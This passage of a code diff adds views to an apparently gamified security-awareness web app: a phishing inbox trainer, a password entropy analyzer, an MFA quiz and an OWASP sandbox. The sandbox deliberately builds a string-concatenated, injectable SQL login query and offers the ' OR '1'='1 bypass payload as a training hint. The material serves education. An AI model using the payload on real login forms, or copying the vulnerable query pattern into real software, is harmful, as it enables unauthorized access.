+                  let cls = 'btn-secondary text-left';
+                  if (revealed && idx === dq.answer) cls = 'border tint-success text-left';
+                  else if (revealed && chosen && idx !== dq.answer) cls = 'border tint-error text-left';
+                  return `
+                    <button type="button" data-daily="${idx}" ${revealed ? 'disabled' : ''} class="focus-ring ${cls} text-xs sm:text-sm px-3 py-2.5 rounded-lg leading-snug">
+                      ${escapeHtml(opt)}
+                    </button>
+                  `;
+                }).join('')}
+              </div>
+              ${ui.dailyChoice !== null ? `
+                <div class="text-xs p-3 rounded-lg border ${ui.dailyChoice === dq.answer ? 'tint-success' : 'tint-warning'} leading-relaxed">
+                  <strong>${ui.dailyChoice === dq.answer ? 'Correct.' : 'Not quite.'}</strong> ${escapeHtml(dq.explain)}
+                </div>
+              ` : ''}
+            </section>
+
+            <section class="lg:col-span-2 bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 sm:p-5 space-y-3">
+              <div class="flex items-center justify-between">
+                <h2 class="text-sm font-semibold">Achievements</h2>
+                <span class="text-xs text-[var(--muted-foreground)] tabular-nums">${earnedCount}/${BADGES.length} unlocked</span>
+              </div>
+              <div class="divide-y divide-[var(--card-border)]">
+                ${BADGES.map((b) => {
+                  const ok = b.check(state);
+                  return `
+                    <div class="py-2.5 first:pt-0 last:pb-0 flex items-start gap-2.5">
+                      <span class="w-6 h-6 rounded-md border flex items-center justify-center shrink-0 mt-0.5 ${ok ? 'tint-success' : 'tint-muted'}">
+                        ${ok ? icon('check', 13) : icon('shield', 13)}
+                      </span>
+                      <div class="min-w-0">
+                        <div class="text-xs font-semibold ${ok ? '' : 'text-[var(--muted-foreground)]'}">${escapeHtml(b.title)}</div>
+                        <div class="text-xs text-[var(--muted-foreground)]">${escapeHtml(b.desc)}</div>
+                      </div>
+                    </div>
+                  `;
+                }).join('')}
+              </div>
+            </section>
+          </div>
+        </div>
+      `;
+    }
+
+    function bindOverview() {
+      document.querySelectorAll('[data-jump]').forEach((el) => {
+        el.addEventListener('click', () => {
+          ui.tab = el.dataset.jump;
+          render();
+          window.scrollTo({ top: 0, behavior: 'smooth' });
+        });
+      });
+      const resetBtn = document.getElementById('btn-reset-open');
+      if (resetBtn) {
+        resetBtn.addEventListener('click', () => {
+          const modal = document.getElementById('confirm-modal');
+          modal.classList.remove('hidden');
+          modal.classList.add('flex');
+        });
+      }
+      document.querySelectorAll('[data-daily]').forEach((btn) => {
+        btn.addEventListener('click', () => {
+          if (ui.dailyChoice !== null) return;
+          const idx = Number(btn.dataset.daily);
+          const dq = QUIZ_QUESTIONS[ui.dailyIdx];
+          ui.dailyChoice = idx;
+          if (idx === dq.answer && !state.dailyAnswered) {
+            state.dailyAnswered = true;
+            addXp(30, 'Daily Security Check', true);
+          } else if (idx !== dq.answer) {
+            addXp(0, '', false);
+          }
+          render();
+        });
+      });
+    }
+
+    // =========================================================
+    // VIEW 2: PHISHING INBOX INSPECTOR
+    // =========================================================
+    function renderPhishing() {
+      const selected = PHISHING_EMAILS.find((e) => e.id === ui.phishSelectedId) || PHISHING_EMAILS[0];
+      const result = state.phishing[selected.id] || null;
+      if (!ui.phishDraftClues[selected.id]) ui.phishDraftClues[selected.id] = new Set();
+      const draftSet = ui.phishDraftClues[selected.id];
+      const totalClues = selected.bodyParts.filter((p) => p.clueId && !p.clueId.startsWith('ok')).length;
+      const doneCount = Object.keys(state.phishing).length;
+
+      const listHtml = PHISHING_EMAILS.map((em) => {
+        const res = state.phishing[em.id];
+        const active = em.id === selected.id;
+        return `
+          <button type="button" data-email="${em.id}" class="focus-ring w-full text-left p-3 border-b border-[var(--card-border)] transition-colors ${active ? 'surface-subtle' : 'hover-surface'}">
+            <div class="flex items-center justify-between gap-2 mb-0.5">
+              <span class="text-xs font-semibold truncate">${escapeHtml(em.fromName)}</span>
+              <span class="text-xs text-[var(--muted-foreground)] shrink-0">${escapeHtml(em.time)}</span>
+            </div>
+            <div class="text-xs truncate mb-1 ${active ? 'font-medium' : ''}">${escapeHtml(em.subject)}</div>
+            <div class="flex items-center justify-between gap-2">
+              <span class="text-xs text-[var(--muted-foreground)] truncate">${escapeHtml(em.difficulty)}</span>
+              ${res ? `<span class="text-xs px-1.5 py-0.5 rounded border shrink-0 ${res.correct ? 'tint-success' : 'tint-error'}">${res.correct ? 'Passed' : 'Missed'}</span>` : `<span class="text-xs text-[var(--muted-foreground)]">Pending</span>`}
+            </div>
+          </button>
+        `;
+      }).join('');
+
+      const bodyHtml = selected.bodyParts.map((part) => {
+        if (part.link) {
+          const isOkLink = part.clueId && part.clueId.startsWith('ok');
+          const flagged = draftSet.has(part.clueId);
+          let cls = 'clue-token underline font-mono text-xs';
+          if (result && !isOkLink) cls += flagged ? ' revealed-ok' : ' revealed-miss';
+          else if (flagged) cls += ' flagged';
+          return `<button type="button" class="${cls} break-all" data-clue="${part.clueId || ''}" data-href="${escapeHtml(part.href)}" title="Hover or click to inspect link destination">${escapeHtml(part.label)}</button>`;
+        }
+        if (part.clueId) {
+          const flagged = draftSet.has(part.clueId);
+          let cls = 'clue-token';
+          if (result) cls += flagged ? ' revealed-ok' : ' revealed-miss';
+          else if (flagged) cls += ' flagged';
+          return `<span role="button" tabindex="0" class="${cls}" data-clue="${part.clueId}" title="Click to flag as suspicious clue">${escapeHtml(part.text)}</span>`;
+        }
+        return escapeHtml(part.text);
+      }).join('');
+
+      const headerRows = Object.entries(selected.headers).map(([k, v]) => {
+        const isFail = /FAIL|NONE|SOFTFAIL/i.test(v);
+        const isPass = /PASS/i.test(v);
+        return `
+          <div class="flex flex-col sm:flex-row sm:gap-3 py-1 border-b border-[var(--card-border)] last:border-b-0 text-xs">
+            <span class="font-mono font-semibold text-[var(--muted-foreground)] sm:w-36 shrink-0">${escapeHtml(k)}</span>
+            <span class="font-mono break-all ${isFail ? 'text-[var(--error)]' : isPass ? 'text-[var(--success)]' : ''}">${escapeHtml(v)}</span>
+          </div>
+        `;
+      }).join('');
+
+      return `
+        <div class="view-enter space-y-4">
+          <div class="flex flex-wrap items-center justify-between gap-2">
+            <div>
+              <h1 class="text-lg sm:text-xl font-semibold tracking-tight">Phishing Inbox Inspector</h1>
+              <p class="text-xs sm:text-sm text-[var(--muted-foreground)]">Inspect sender headers, hover links to preview true destinations, click suspicious phrases, and classify each email.</p>
+            </div>
+            <span class="text-xs font-mono tabular-nums px-2.5 py-1 rounded-md border tint-muted">${doneCount}/${PHISHING_EMAILS.length} classified</span>
+          </div>
+
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-xl overflow-hidden grid grid-cols-1 md:grid-cols-12 min-h-[500px]">
+            <!-- Inbox List -->
+            <div class="md:col-span-4 border-b md:border-b-0 md:border-r border-[var(--border)] ${ui.phishMobileDetail ? 'hidden md:block' : 'block'}">
+              <div class="px-3 py-2.5 border-b border-[var(--border)] surface-subtle flex items-center justify-between text-xs font-semibold">
+                <span>Training Inbox</span>
+                <span class="text-[var(--muted-foreground)] tabular-nums">${PHISHING_EMAILS.length} messages</span>
+              </div>
+              <div>${listHtml}</div>
+            </div>
+
+            <!-- Email Detail Pane -->
+            <div class="md:col-span-8 flex flex-col ${ui.phishMobileDetail ? 'block' : 'hidden md:flex'}">
+              <div class="p-4 border-b border-[var(--border)] space-y-2.5">
+                <button type="button" id="phish-back" class="md:hidden text-xs font-medium text-[var(--link)] inline-flex items-center gap-1 mb-1">
+                  ${icon('back', 14)} Back to inbox
+                </button>
+                <div class="flex flex-wrap items-start justify-between gap-2">
+                  <h2 class="text-base font-semibold leading-snug">${escapeHtml(selected.subject)}</h2>
+                  <button type="button" id="phish-toggle-headers" class="btn-secondary focus-ring text-xs px-2.5 py-1 rounded-md shrink-0">
+                    ${ui.phishShowHeaders ? 'Hide Headers' : 'Inspect Headers'}
+                  </button>
+                </div>
+                <div class="text-xs space-y-0.5 text-[var(--muted-foreground)]">
+                  <div>From: <strong class="text-[var(--foreground)]">${escapeHtml(selected.fromName)}</strong> <span class="font-mono">&lt;${escapeHtml(selected.fromAddr)}&gt;</span></div>
+                  <div>To: <span class="font-mono">${escapeHtml(selected.toAddr)}</span> · ${escapeHtml(selected.time)}</div>
+                </div>
+                ${ui.phishShowHeaders ? `<div class="mt-2 p-3 rounded-lg border border-[var(--card-border)] surface-code">${headerRows}</div>` : ''}
+              </div>
+
+              <!-- Body -->
+              <div class="p-4 sm:p-5 flex-1 space-y-4">
+                <div class="text-xs text-[var(--muted-foreground)] flex flex-wrap items-center justify-between gap-2">
+                  <span>Tip: Tap dashed phrases to flag red flags ${totalClues > 0 ? `(<span class="tabular-nums font-medium text-[var(--foreground)]">${draftSet.size}</span> flagged)` : ''}.</span>
+                </div>
+                <div class="text-sm leading-relaxed whitespace-pre-wrap p-4 rounded-lg border border-[var(--card-border)] bg-[var(--content)]">${bodyHtml}</div>
+
+                <!-- Live URL Inspector Bar -->
+                <div id="phish-url-bar" class="text-xs font-mono px-3 py-2 rounded-lg border border-[var(--card-border)] surface-subtle flex items-center gap-2 overflow-x-auto">
+                  <span class="text-[var(--muted-foreground)] shrink-0">Link Preview:</span>
+                  <span id="phish-url-val" class="truncate">${ui.phishHoverUrl ? escapeHtml(ui.phishHoverUrl) : 'Hover or tap any link above to reveal its true URL safely'}</span>
+                </div>
+
+                <!-- Verdict Controls -->
+                ${!result ? `
+                  <div class="pt-2 space-y-2">
+                    <div class="text-xs font-semibold">Classify this email:</div>
+                    <div class="flex flex-wrap gap-2">
+                      <button type="button" data-verdict="safe" class="btn-secondary focus-ring text-xs sm:text-sm font-medium px-4 py-2 rounded-lg">Safe / Legitimate</button>
+                      <button type="button" data-verdict="suspicious" class="btn-secondary focus-ring text-xs sm:text-sm font-medium px-4 py-2 rounded-lg">Suspicious</button>
+                      <button type="button" data-verdict="phishing" class="btn-primary focus-ring text-xs sm:text-sm font-medium px-4 py-2 rounded-lg">Phishing / Attack</button>
+                    </div>
+                  </div>
+                ` : `
+                  <div class="p-4 rounded-xl border space-y-2.5 ${result.correct ? 'tint-success' : 'tint-error'}">
+                    <div class="flex flex-wrap items-center justify-between gap-2">
+                      <div class="text-sm font-semibold">
+                        ${result.correct ? 'Correct classification!' : `Incorrect — true verdict: ${selected.verdict.toUpperCase()}`}
+                      </div>
+                      <span class="text-xs font-mono">You chose: ${escapeHtml(result.verdict.toUpperCase())}</span>
+                    </div>
+                    <div class="text-xs space-y-1 text-[var(--foreground)]">
+                      <div class="font-semibold">Key indicators:</div>
+                      <ul class="list-disc pl-4 space-y-1">
+                        ${selected.indicators.map((i) => `<li>${escapeHtml(i)}</li>`).join('')}
+                      </ul>
+                    </div>
+                    <div class="text-xs pt-1 border-t border-current/20 text-[var(--foreground)]">
+                      <strong>Recommended action:</strong> ${escapeHtml(selected.remediation)}
+                    </div>
+                    <div class="pt-1 flex justify-end">
+                      <button type="button" id="phish-next" class="btn-primary focus-ring text-xs font-medium px-3.5 py-2 rounded-lg inline-flex items-center gap-1.5">
+                        Next Email ${icon('arrow', 13)}
+                      </button>
+                    </div>
+                  </div>
+                `}
+              </div>
+            </div>
+          </div>
+        </div>
+      `;
+    }
+
+    function bindPhishing() {
+      const selected = PHISHING_EMAILS.find((e) => e.id === ui.phishSelectedId) || PHISHING_EMAILS[0];
+      const result = state.phishing[selected.id];
+
+      document.querySelectorAll('[data-email]').forEach((btn) => {
+        btn.addEventListener('click', () => {
+          ui.phishSelectedId = btn.dataset.email;
+          ui.phishMobileDetail = true;
+          ui.phishHoverUrl = '';
+          render();
+        });
+      });
+
+      const back = document.getElementById('phish-back');
+      if (back) back.addEventListener('click', () => { ui.phishMobileDetail = false; render(); });
+
+      const hdrBtn = document.getElementById('phish-toggle-headers');
+      if (hdrBtn) hdrBtn.addEventListener('click', () => { ui.phishShowHeaders = !ui.phishShowHeaders; render(); });
+
+      document.querySelectorAll('[data-href]').forEach((el) => {
+        const showUrl = () => {
+          ui.phishHoverUrl = el.dataset.href;
+          const val = document.getElementById('phish-url-val');
+          if (val) val.textContent = el.dataset.href;
+        };
+        el.addEventListener('mouseenter', showUrl);
+        el.addEventListener('focus', showUrl);
+      });
+
+      document.querySelectorAll('[data-clue]').forEach((el) => {
+        const toggle = () => {
+          if (result || !el.dataset.clue || el.dataset.clue.startsWith('ok')) return;
+          const s = ui.phishDraftClues[selected.id];
+          if (s.has(el.dataset.clue)) s.delete(el.dataset.clue);
+          else s.add(el.dataset.clue);
+          if (el.dataset.href) ui.phishHoverUrl = el.dataset.href;
+          render();
+        };
+        el.addEventListener('click', toggle);
+        el.addEventListener('keydown', (ev) => {
+          if (ev.key === 'Enter' || ev.key === ' ') { ev.preventDefault(); toggle(); }
+        });
+      });
+
+      document.querySelectorAll('[data-verdict]').forEach((btn) => {
+        btn.addEventListener('click', () => {
+          const verdict = btn.dataset.verdict;
+          const correct = verdict === selected.verdict;
+          const foundClues = ui.phishDraftClues[selected.id] ? ui.phishDraftClues[selected.id].size : 0;
+          state.phishing[selected.id] = { correct, verdict, foundClues };
+          if (correct) {
+            const bonus = Math.min(foundClues * 10, 30);
+            addXp(50 + bonus, `Identified "${selected.verdict}" email`, true);
+          } else {
+            addXp(10, 'Reviewed phishing breakdown', false);
+          }
+          render();
+        });
+      });
+
+      const nextBtn = document.getElementById('phish-next');
+      if (nextBtn) {
+        nextBtn.addEventListener('click', () => {
+          const idx = PHISHING_EMAILS.findIndex((e) => e.id === selected.id);
+          const next = PHISHING_EMAILS[(idx + 1) % PHISHING_EMAILS.length];
+          ui.phishSelectedId = next.id;
+          ui.phishHoverUrl = '';
+          ui.phishShowHeaders = false;
+          render();
+        });
+      }
+    }
+
+    // =========================================================
+    // VIEW 3: PASSWORD & AUTH FORGE
+    // =========================================================
+    function renderAuth() {
+      const a = analyzePassword(ui.pwInput);
+      const scenarios = [
+        { name: 'Online (Throttled)', rate: '10 guesses/sec', val: a.crack[0] },
+        { name: 'Online (Unthrottled)', rate: '1,000 guesses/sec', val: a.crack[1] },
+        { name: 'Offline Slow (Argon2/bcrypt)', rate: '100K/sec cluster', val: a.crack[2] },
+        { name: 'Offline Fast (MD5/SHA1 GPU)', rate: '100B/sec rig', val: a.crack[3] },
+      ];
+      const sc = MFA_SCENARIOS[ui.mfaIdx];
+      const mfaDone = Object.values(state.auth.mfaSolved).filter(Boolean).length;
+
+      return `
+        <div class="view-enter space-y-5">
+          <div>
+            <h1 class="text-lg sm:text-xl font-semibold tracking-tight">Password &amp; Auth Forge</h1>
+            <p class="text-xs sm:text-sm text-[var(--muted-foreground)]">Measure real entropy, compare hashing resistance across threat models, generate Diceware passphrases, and master MFA resilience.</p>
+          </div>
+
+          <div class="grid grid-cols-1 lg:grid-cols-12 gap-4">
+            <!-- Password Entropy Lab -->
+            <section class="lg:col-span-7 bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 sm:p-5 space-y-4">
+              <div class="flex items-center justify-between gap-2">
+                <h2 class="text-sm font-semibold">Live Entropy &amp; Crack-Time Analyzer</h2>
+                <span class="text-xs px-2 py-0.5 rounded border font-medium ${a.tone}">${escapeHtml(a.label)} · <span class="tabular-nums">${a.entropy} bits</span></span>
+              </div>
+
+              <div class="flex gap-2">
+                <input id="pw-input" type="${ui.pwVisible ? 'text' : 'password'}" value="${escapeHtml(ui.pwInput)}"
+                  placeholder="Try a weak password vs a 4-word passphrase..."
+                  class="focus-ring flex-1 min-w-0 bg-[var(--content)] border border-[var(--border)] rounded-lg px-3 py-2 text-sm font-mono" autocomplete="off" spellcheck="false" />
+                <button type="button" id="pw-toggle" class="btn-secondary focus-ring text-xs px-3 py-2 rounded-lg shrink-0">${ui.pwVisible ? 'Hide' : 'Show'}</button>
+              </div>
+
+              <!-- Quick sample pills -->
+              <div class="flex flex-wrap items-center gap-1.5 text-xs">
+                <span class="text-[var(--muted-foreground)]">Test:</span>
+                ${['P@ssw0rd2026', 'qwerty1234', 'Tr0ub4dor&3', 'Cedar-Harbor-Beacon-48!'].map((ex) => `
+                  <button type="button" data-pw-sample="${escapeHtml(ex)}" class="px-2 py-1 rounded border border-[var(--card-border)] hover-surface font-mono text-xs">${escapeHtml(ex)}</button>
+                `).join('')}
+              </div>
+
+              <!-- Meter bar -->
+              <div class="space-y-1.5">
+                <div class="grid grid-cols-5 gap-1.5">
+                  ${[1,2,3,4,5].map((i) => {
+                    const active = a.score >= i;
+                    const color = a.score >= 4 ? 'var(--success)' : a.score === 3 ? 'var(--warning)' : 'var(--error)';
+                    return `<div class="h-2 rounded-full transition-all" style="background:${active ? color : 'var(--border)'};"></div>`;
+                  }).join('')}
+                </div>
+                <div class="flex flex-wrap gap-x-4 gap-y-1 text-xs">
+                  <span class="${a.hasLower ? 'text-[var(--success)]' : 'text-[var(--muted-foreground)]'}">${a.hasLower ? '✓' : '○'} lowercase</span>
+                  <span class="${a.hasUpper ? 'text-[var(--success)]' : 'text-[var(--muted-foreground)]'}">${a.hasUpper ? '✓' : '○'} UPPERCASE</span>
+                  <span class="${a.hasDigit ? 'text-[var(--success)]' : 'text-[var(--muted-foreground)]'}">${a.hasDigit ? '✓' : '○'} digits</span>
+                  <span class="${a.hasSym ? 'text-[var(--success)]' : 'text-[var(--muted-foreground)]'}">${a.hasSym ? '✓' : '○'} symbols</span>
+                  <span class="text-[var(--muted-foreground)] tabular-nums">length: ${ui.pwInput.length} · pool: ${a.pool}</span>
+                </div>
+              </div>
+
+              <!-- Crack time grid -->
+              <div class="grid grid-cols-1 sm:grid-cols-2 gap-2.5">
+                ${scenarios.map((s) => `
+                  <div class="p-3 rounded-lg border border-[var(--card-border)] surface-subtle space-y-0.5">
+                    <div class="text-xs text-[var(--muted-foreground)]">${escapeHtml(s.name)}</div>
+                    <div class="text-sm font-semibold font-mono tabular-nums">${escapeHtml(formatDuration(s.val))}</div>
+                    <div class="text-xs text-[var(--muted-foreground)]">${escapeHtml(s.rate)}</div>
+                  </div>
+                `).join('')}
+              </div>
+
+              <!-- Analysis feedback -->
+              <div class="p-3 rounded-lg border border-[var(--card-border)] space-y-1 text-xs">
+                <div class="font-semibold">Diagnostics:</div>
+                <ul class="list-disc pl-4 space-y-0.5 text-[var(--muted-foreground)]">
+                  ${a.flags.map((f) => `<li>${escapeHtml(f)}</li>`).join('')}
+                </ul>
+                ${state.auth.strongTested ? `<div class="pt-1 text-[var(--success)] font-medium">✓ Lab goal completed: You tested a 70+ bit password (+40 XP).</div>` : `<div class="pt-1 text-[var(--muted-foreground)]">Goal: Enter or generate a password reaching <strong>70+ bits</strong> of entropy to earn +40 XP.</div>`}
+              </div>
+            </section>
+
+            <!-- Passphrase Generator -->
+            <section class="lg:col-span-5 bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 sm:p-5 flex flex-col justify-between gap-4">
+              <div class="space-y-4">
+                <h2 class="text-sm font-semibold">Diceware Passphrase Generator</h2>
+                <p class="text-xs text-[var(--muted-foreground)] leading-relaxed">
+                  Random multi-word passphrases are easier for humans to remember and dramatically stronger against cracking rigs than short mangled passwords like <span class="font-mono">P@ssw0rd!</span>.
+                </p>
+                <div class="space-y-3 text-xs">
+                  <label class="flex items-center justify-between gap-3">
+                    <span>Word count: <strong class="tabular-nums">${ui.pwWords}</strong></span>
+                    <input id="pw-words" type="range" min="3" max="7" value="${ui.pwWords}" class="accent-[var(--primary)] w-36" />
+                  </label>
+                  <div class="flex items-center justify-between gap-3">
+                    <span>Separator</span>
+                    <select id="pw-sep" class="focus-ring bg-[var(--content)] border border-[var(--border)] rounded-md px-2 py-1 text-xs font-mono">
+                      ${['-','_','.',' '].map((s) => `<option value="${s}" ${ui.pwSep === s ? 'selected' : ''}>${s === ' ' ? 'space' : s}</option>`).join('')}
+                    </select>
+                  </div>
+                  <label class="flex items-center justify-between gap-3 cursor-pointer">
+                    <span>Append random digits &amp; symbol</span>
+                    <input id="pw-num" type="checkbox" ${ui.pwNum ? 'checked' : ''} class="accent-[var(--primary)] w-4 h-4" />
+                  </label>
+                </div>
+
+                <div class="p-3 rounded-lg border border-[var(--card-border)] surface-code font-mono text-sm break-all min-h-[48px] flex items-center">
+                  ${escapeHtml(ui.pwGenerated || 'Click Generate below')}
+                </div>
+
+                <div class="flex flex-wrap gap-2">
+                  <button type="button" id="pw-gen" class="btn-primary focus-ring text-xs font-medium px-3.5 py-2 rounded-lg inline-flex items-center gap-1.5">${icon('refresh', 13)} Generate</button>
+                  <button type="button" id="pw-use" class="btn-secondary focus-ring text-xs font-medium px-3 py-2 rounded-lg" ${!ui.pwGenerated ? 'disabled' : ''}>Analyze It</button>
+                  <button type="button" id="pw-copy" class="btn-secondary focus-ring text-xs font-medium px-3 py-2 rounded-lg inline-flex items-center gap-1.5" ${!ui.pwGenerated ? 'disabled' : ''}>${icon('copy', 13)} Copy</button>
+                </div>
+              </div>
+
+              <div class="text-xs p-3 rounded-lg border tint-muted">
+                <strong>Key takeaway:</strong> Always pair unique passwords stored in a password manager with phishing-resistant MFA. Never reuse passwords across sites.
+              </div>
+            </section>
+          </div>
+
+          <!-- MFA Resilience Challenge -->
+          <section class="bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 sm:p-5 space-y-4">
+            <div class="flex flex-wrap items-center justify-between gap-2">
+              <div>
+                <h2 class="text-sm font-semibold">MFA Attack Resistance Challenge</h2>
+                <p class="text-xs text-[var(--muted-foreground)]">Pick the strongest defense that neutralizes the described attack scenario.</p>
+              </div>
+              <span class="text-xs font-mono tabular-nums px-2 py-0.5 rounded border tint-muted">${mfaDone}/${MFA_SCENARIOS.length} solved</span>
+            </div>
+
+            <div class="flex flex-wrap gap-1.5">
+              ${MFA_SCENARIOS.map((m, i) => `
+                <button type="button" data-mfa-tab="${i}" class="focus-ring text-xs px-2.5 py-1.5 rounded-lg border font-medium ${
+                  ui.mfaIdx === i ? 'border-[var(--primary)] tint-primary' : state.auth.mfaSolved[m.id] ? 'tint-success border' : 'border-[var(--card-border)] hover-surface'
+                }">${escapeHtml(m.attack)}${state.auth.mfaSolved[m.id] ? ' ✓' : ''}</button>
+              `).join('')}
+            </div>
+
+            <div class="p-4 rounded-lg border border-[var(--card-border)] surface-subtle space-y-3">
+              <div class="text-sm font-semibold">${escapeHtml(sc.attack)}</div>
+              <p class="text-xs sm:text-sm text-[var(--muted-foreground)]">${escapeHtml(sc.desc)}</p>
+              <div class="flex flex-wrap gap-2">
+                ${['Password Only', 'SMS OTP', 'TOTP App', 'Push Approval', 'FIDO2 Passkey'].map((opt) => `
+                  <button type="button" data-mfa-pick="${escapeHtml(opt)}" class="btn-secondary focus-ring text-xs font-medium px-3 py-2 rounded-lg">${escapeHtml(opt)}</button>
+                `).join('')}
+              </div>
+              ${ui.mfaFeedback && ui.mfaFeedback.id === sc.id ? `
+                <div class="text-xs p-3 rounded-lg border ${ui.mfaFeedback.ok ? 'tint-success' : 'tint-error'} leading-relaxed">
+                  <strong>${ui.mfaFeedback.ok ? 'Strong choice!' : 'Bypassed by this attack.'}</strong> ${escapeHtml(sc.explain)}
+                </div>
+              ` : ''}
+            </div>
+          </section>
+        </div>
+      `;
+    }
+
+    function bindAuth() {
+      const inp = document.getElementById('pw-input');
+      if (inp) {
+        inp.addEventListener('input', () => {
+          ui.pwInput = inp.value;
+          const pos = inp.selectionStart;
+          const res = analyzePassword(ui.pwInput);
+          if (res.entropy >= 70 && !state.auth.strongTested) {
+            state.auth.strongTested = true;
+            addXp(40, 'Reached 70+ bits password entropy', true);
+          }
+          render();
+          const next = document.getElementById('pw-input');
+          if (next) {
+            next.focus();
+            try { next.setSelectionRange(pos, pos); } catch {}
+          }
+        });
+      }
+      const tog = document.getElementById('pw-toggle');
+      if (tog) tog.addEventListener('click', () => { ui.pwVisible = !ui.pwVisible; render(); });
+
+      document.querySelectorAll('[data-pw-sample]').forEach((btn) => {
+        btn.addEventListener('click', () => {
+          ui.pwInput = btn.dataset.pwSample;
+          const res = analyzePassword(ui.pwInput);
+          if (res.entropy >= 70 && !state.auth.strongTested) {
+            state.auth.strongTested = true;
+            addXp(40, 'Reached 70+ bits password entropy', true);
+          }
+          render();
+        });
+      });
+
+      const wordsEl = document.getElementById('pw-words');
+      if (wordsEl) wordsEl.addEventListener('input', () => { ui.pwWords = Number(wordsEl.value); ui.pwGenerated = generatePassphrase(); render(); });
+      const sepEl = document.getElementById('pw-sep');
+      if (sepEl) sepEl.addEventListener('change', () => { ui.pwSep = sepEl.value; ui.pwGenerated = generatePassphrase(); render(); });
+      const numEl = document.getElementById('pw-num');
+      if (numEl) numEl.addEventListener('change', () => { ui.pwNum = numEl.checked; ui.pwGenerated = generatePassphrase(); render(); });
+
+      const genBtn = document.getElementById('pw-gen');
+      if (genBtn) genBtn.addEventListener('click', () => { ui.pwGenerated = generatePassphrase(); render(); });
+      const useBtn = document.getElementById('pw-use');
+      if (useBtn) useBtn.addEventListener('click', () => {
+        ui.pwInput = ui.pwGenerated;
+        const res = analyzePassword(ui.pwInput);
+        if (res.entropy >= 70 && !state.auth.strongTested) {
+          state.auth.strongTested = true;
+          addXp(40, 'Generated & analyzed 70+ bit passphrase', true);
+        }
+        render();
+      });
+      const copyBtn = document.getElementById('pw-copy');
+      if (copyBtn) copyBtn.addEventListener('click', () => copyText(ui.pwGenerated, 'Passphrase copied'));
+
+      document.querySelectorAll('[data-mfa-tab]').forEach((b) => {
+        b.addEventListener('click', () => { ui.mfaIdx = Number(b.dataset.mfaTab); render(); });
+      });
+      document.querySelectorAll('[data-mfa-pick]').forEach((b) => {
+        b.addEventListener('click', () => {
+          const sc = MFA_SCENARIOS[ui.mfaIdx];
+          const pick = b.dataset.mfaPick;
+          const ok = sc.resistant.includes(pick);
+          ui.mfaFeedback = { id: sc.id, ok, pick };
+          if (ok && !state.auth.mfaSolved[sc.id]) {
+            state.auth.mfaSolved[sc.id] = true;
+            addXp(30, `Defended against ${sc.attack}`, true);
+          } else if (!ok) {
+            addXp(0, '', false);
+          }
+          render();
+        });
+      });
+    }
+
+    // =========================================================
+    // VIEW 4: OWASP TOP 10 SANDBOX
+    // =========================================================
+    function renderOwasp() {
+      const subTabs = [
+        { id: 'sqli', label: 'SQL Injection', done: state.owasp.sqliFixed },
+        { id: 'xss', label: 'Reflected XSS', done: state.owasp.xssFixed },
+        { id: 'idor', label: 'IDOR / API Auth', done: state.owasp.idorFixed },
+        { id: 'secrets', label: 'Code Audit', done: state.owasp.secretsDone },
+      ];
+
+      let content = '';
+      if (ui.owaspSub === 'sqli') {
+        const preview = ui.sqliSafeMode
+          ? `SELECT id, username, role FROM users WHERE username = $1 AND password = $2;\n-- Bound params: [${JSON.stringify(ui.sqliUser)}, ${JSON.stringify(ui.sqliPass)}]`
+          : `SELECT id, username, role FROM users WHERE username = '${ui.sqliUser}' AND password = '${ui.sqliPass}';`;
+
+        content = `
+          <div class="grid grid-cols-1 lg:grid-cols-2 gap-4">
+            <div class="bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 sm:p-5 space-y-4">
+              <div class="flex items-start justify-between gap-2">
+                <div>
+                  <span class="text-xs px-2 py-0.5 rounded border tint-warning">A03:2021 · Injection</span>
+                  <h2 class="text-base font-semibold mt-1.5">Simulated Admin Login</h2>
+                </div>
+                <label class="flex items-center gap-2 text-xs font-medium cursor-pointer shrink-0">
+                  <input id="sqli-safe" type="checkbox" ${ui.sqliSafeMode ? 'checked' : ''} class="accent-[var(--success)] w-4 h-4" />
+                  <span>Parameterized Fix</span>
+                </label>
+              </div>
+              <p class="text-xs text-[var(--muted-foreground)] leading-relaxed">
+                <strong>Mission:</strong> (1) Bypass authentication without knowing the password using SQL injection (e.g., <code class="font-mono">' OR '1'='1</code>). (2) Enable <strong>Parameterized Fix</strong> and test the exact same payload to confirm it is blocked.
+              </p>
+              <div class="space-y-2.5">
+                <label class="block text-xs space-y-1">
+                  <span class="text-[var(--muted-foreground)]">Username</span>
+                  <input id="sqli-user" type="text" value="${escapeHtml(ui.sqliUser)}" placeholder="admin" class="focus-ring w-full bg-[var(--content)] border border-[var(--border)] rounded-lg px-3 py-2 text-sm font-mono" />
+                </label>
+                <label class="block text-xs space-y-1">
+                  <span class="text-[var(--muted-foreground)]">Password</span>
+                  <input id="sqli-pass" type="text" value="${escapeHtml(ui.sqliPass)}" placeholder="Try: ' OR '1'='1" class="focus-ring w-full bg-[var(--content)] border border-[var(--border)] rounded-lg px-3 py-2 text-sm font-mono" />
+                </label>
+              </div>
+              <div class="flex flex-wrap gap-2">
+                <button type="button" id="sqli-run" class="btn-primary focus-ring text-xs font-medium px-4 py-2 rounded-lg">Run Login Query</button>
+                <button type="button" id="sqli-fill" class="btn-secondary focus-ring text-xs px-3 py-2 rounded-lg">Insert Payload</button>
+              </div>
+              ${ui.sqliResult ? `
+                <div class="text-xs p-3 rounded-lg border ${ui.sqliResult.tone} space-y-1">
+                  <div class="font-semibold">${escapeHtml(ui.sqliResult.title)}</div>
+                  <div>${escapeHtml(ui.sqliResult.detail)}</div>
+                </div>
+              ` : ''}
+            </div>
+
+            <div class="bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 sm:p-5 space-y-3">
+              <div class="flex items-center justify-between text-xs">
+                <span class="font-semibold">Live SQL Query Preview</span>
+                <span class="px-2 py-0.5 rounded border ${ui.sqliSafeMode ? 'tint-success' : 'tint-error'}">${ui.sqliSafeMode ? 'Safe (Prepared)' : 'Vulnerable (Concat)'}</span>
+              </div>
+              <pre class="p-3 rounded-lg border border-[var(--card-border)] surface-code text-xs font-mono whitespace-pre-wrap break-all leading-relaxed">${escapeHtml(preview)}</pre>
+              <div class="text-xs text-[var(--muted-foreground)] space-y-1.5 pt-1">
